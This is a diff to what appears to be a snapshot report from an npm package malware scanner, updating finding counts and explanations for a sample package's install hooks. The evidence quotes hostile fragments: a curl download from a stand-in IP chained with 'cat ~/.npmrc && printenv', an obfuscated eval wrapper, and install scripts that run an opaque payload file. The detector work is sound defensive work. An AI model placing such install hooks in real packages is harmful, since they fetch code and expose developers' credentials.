@@ -67,14 +67,14 @@
         "label": "Features",
         "status": "ok",
         "duration_ms": 0,
-        "detail": "1 JavaScript file analysed, 28 features"
+        "detail": "2 JavaScript files analysed, 28 features"
       },
       {
         "id": "plugins",
         "label": "Plugins",
         "status": "ok",
         "duration_ms": 0,
-        "detail": "4 ran, 0 skipped, 0 failed; 24 findings"
+        "detail": "4 ran, 0 skipped, 0 failed; 25 findings"
       },
       {
         "id": "rules",
@@ -202,7 +202,7 @@
         "in_script": true,
         "counted": true,
         "suppressed_by": null,
-        "explanation": "The code uses _0x-style names produced by obfuscators. It runs at install time.",
+        "explanation": "The code uses names that obfuscators produce, such as _0x1a2b or \\u0065val. It runs at install time.",
         "evidence": [
           {
             "kind": "file",
@@ -299,12 +299,17 @@
         "in_script": true,
         "counted": false,
         "suppressed_by": null,
-        "explanation": "An install script runs a file from the package that was not read as text, so its code was not analysed.",
+        "explanation": "An install script runs a file from the package that could not be read or does not look like a script, so its code may not have been analysed.",
         "evidence": [
           {
             "kind": "manifest_field",
             "location": "package/package.json:7",
             "excerpt": "node payload.dat; node /opt/tool.js; echo aGk= | base64 -d"
+          },
+          {
+            "kind": "file",
+            "location": "package/payload.dat",
+            "excerpt": "got only a pattern search, as its syntax could not be followed"
           }
         ]
       },
@@ -512,6 +517,11 @@
             "kind": "file",
             "location": "package/setup.js",
             "excerpt": "preinstall: node setup.js && sh build.sh && node -e \"require('./setup.js')\""
+          },
+          {
+            "kind": "file",
+            "location": "package/payload.dat",
+            "excerpt": "postinstall: node payload.dat; node /opt/tool.js; echo aGk= | base64 -d"
           }
         ]
       },
@@ -736,6 +746,29 @@
         "id": "f24",
         "plugin_id": "code-behaviour",
         "plugin_version": "0.1.0",
+        "signal_id": "code.parse_errors",
+        "family": "code",
+        "group": "code",
+        "severity": "info",
+        "confidence": 1.0,
+        "weight": 0.0,
+        "contribution": 0.0,
+        "in_script": true,
+        "counted": false,
+        "suppressed_by": null,
+        "explanation": "1 file(s) have syntax that the parser could not follow; they got a pattern search as well, which is less precise.",
+        "evidence": [
+          {
+            "kind": "file",
+            "location": "package/payload.dat",
+            "excerpt": ""
+          }
+        ]
+      },
+      {
+        "id": "f25",
+        "plugin_id": "code-behaviour",
+        "plugin_version": "0.1.0",
         "signal_id": "fs.access",
         "family": "fs",
         "group": "capability",
@@ -841,9 +874,9 @@
     "           features ok > plugins ok > rules ok > ml disabled > risk ok > policy ok >",
     "           install skipped > audit skipped",
     "",
-    "Findings: 24 (4 counted in the score)",
+    "Findings: 25 (4 counted in the score)",
     "  CRITICAL obf.identifier_mangling  package/setup.js:15  [runs at install]",
-    "           The code uses _0x-style names produced by obfuscators. It runs at install time.",
+    "           The code uses names that obfuscators produce, such as _0x1a2b or \\u0065val. It runs at install time.",
     "           > const _0x3f2a = (code) => eval(code);",
     "  CRITICAL hooks.remote_exec  package/package.json:7  [runs at install]",
     "           An install script downloads code and runs it straight away.",
@@ -855,7 +888,7 @@
     "           The code names a credential or shell start-up file. It runs at install time.",
     "           > const file = '.npmrc';",
     "  HIGH     hooks.runs_unreadable  package/package.json:7  [runs at install; not counted]",
-    "           An install script runs a file from the package that was not read as text, so its code was not analysed.",
+    "           An install script runs a file from the package that could not be read or does not look like a script, so its code may not have been analysed.",
     "           > node payload.dat; node /opt/tool.js; echo aGk= | base64 -d",
     "  HIGH     net.ip_literal  package/setup.js:8  [runs at install; not counted]",
     "           The code contains a public IP address. It runs at install time.",
@@ -872,7 +905,7 @@
     "  HIGH     hooks.network_fetch  package/package.json:6  [runs at install; not counted]",
     "           An install script uses a download tool.",
     "           > curl -O http://192.0.2.1/file && cat ~/.npmrc && printenv",
-    "  ... and 14 more (use --json for all of them)",
+    "  ... and 15 more (use --json for all of them)",
     "",
     "Top reasons:",
     "  - rule install_hook_remote_exec: an install script downloads code and runs it",
